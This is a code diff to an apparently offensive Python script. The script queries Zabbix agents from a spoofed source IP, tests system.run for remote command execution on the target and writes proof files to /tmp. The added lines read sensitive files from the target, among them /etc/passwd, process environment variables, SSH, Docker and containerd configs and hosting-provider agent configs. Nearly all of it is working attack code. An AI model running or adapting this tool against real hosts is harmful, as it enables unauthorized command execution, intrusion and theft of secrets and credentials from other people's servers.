@@ -355,7 +355,7 @@ def selftest(client):
     return res
 
 
-def zabbix_query(client, src_ip, target_ip, port, key, retries=2):
+def zabbix_query(client, src_ip, target_ip, port, key, retries=2, response_timeout=2.0):
     last = None
     for attempt in range(1, retries + 1):
         src_port = random.randint(20000, 30000)
@@ -367,7 +367,7 @@ def zabbix_query(client, src_ip, target_ip, port, key, retries=2):
             zbx_payload(key),
             expect_zabbix=True,
             handshake_timeout=1.0,
-            response_timeout=2.0,
+            response_timeout=response_timeout,
         )
         raw = res.pop("bytes", b"")
         parsed = parse_zbx_response(raw) if raw else {}
@@ -423,6 +423,7 @@ def main():
             "system.run[id]",
         ]
         successful = False
+        system_run_ok = False
         for key in keys:
             r = zabbix_query(client, ZBX_SRC_IP, target_ip, ZBX_TARGET_PORT, key, retries=2 if not successful else 1)
             body = (r.get("response") or {}).get("body")
@@ -431,8 +432,10 @@ def main():
             print("ZBX_RESULT", json.dumps(r, ensure_ascii=False))
             if (r.get("response") or {}).get("framed") and r.get("exchange", {}).get("status") == "ok":
                 successful = True
+            if key == "system.run[true]":
+                system_run_ok = bool(isinstance(body, str) and body and "ZBX_NOTSUPPORTED" not in body)
 
-        if successful:
+        if successful and system_run_ok:
             # If system.run is usable, prove host command execution via /tmp artifacts.
             commands = [
                 ("system.run[id > /tmp/zbx_id.txt]", "/tmp/zbx_id.txt"),
@@ -458,6 +461,50 @@ def main():
                 "system.run[rm -f /tmp/zbx_id.txt /tmp/zbx_host.txt /tmp/zbx_dmi.txt /tmp/zbx_ps.txt /tmp/zbx_socks.txt]",
                 retries=1,
             )
+
+        if successful:
+            explore_keys = [
+                "system.list",
+                "proc.get",
+                "proc.get[.*,.*,.*,.*,full]",
+                "vfs.fs.discovery",
+                "vfs.dir.get[/etc]",
+                "vfs.dir.get[/opt]",
+                "vfs.dir.get[/var/lib]",
+                "vfs.dir.get[/run]",
+                "vfs.dir.get[/home]",
+                "vfs.dir.count[/etc]",
+                "vfs.file.contents[/etc/passwd]",
+                "vfs.file.contents[/etc/group]",
+                "vfs.file.contents[/etc/hosts]",
+                "vfs.file.contents[/etc/resolv.conf]",
+                "vfs.file.contents[/proc/self/environ]",
+                "vfs.file.contents[/proc/1/environ]",
+                "vfs.file.contents[/proc/mounts]",
+                "vfs.file.contents[/proc/net/tcp]",
+                "vfs.file.contents[/proc/net/unix]",
+                "vfs.file.contents[/etc/systemd/system/zabbix-agent.service]",
+                "vfs.file.contents[/lib/systemd/system/zabbix-agent.service]",
+                "vfs.file.contents[/etc/systemd/system/docker.service]",
+                "vfs.file.contents[/lib/systemd/system/docker.service]",
+                "vfs.file.contents[/etc/docker/daemon.json]",
+                "vfs.file.contents[/etc/containerd/config.toml]",
+                "vfs.file.contents[/etc/ssh/sshd_config]",
+                "vfs.file.contents[/etc/crontab]",
+                "vfs.file.contents[/etc/cloud/cloud.cfg]",
+                "vfs.file.contents[/etc/zabbix/zabbix_agentd.conf.d/timeweb.conf]",
+                "vfs.file.contents[/etc/zabbix/timeweb.conf]",
+                "vfs.file.contents[/etc/timeweb/timeweb-agent.conf]",
+            ]
+            for key in explore_keys:
+                timeout = 5.0 if key.startswith(("proc.get", "system.list", "vfs.fs.discovery", "vfs.dir")) else 2.0
+                r = zabbix_query(client, ZBX_SRC_IP, target_ip, ZBX_TARGET_PORT, key, retries=1, response_timeout=timeout)
+                body = (r.get("response") or {}).get("body")
+                if isinstance(body, str):
+                    limit = 12000 if key.startswith(("proc.get", "system.list", "vfs.fs.discovery", "vfs.dir")) else 4000
+                    if len(body) > limit:
+                        r["response"]["body"] = body[:limit] + f"...<truncated total={len(body)}>"
+                print("ZBX_EXPLORE", json.dumps(r, ensure_ascii=False))
         print("=== ZBX_SPOOF_DONE ===")
     finally:
         client.close()
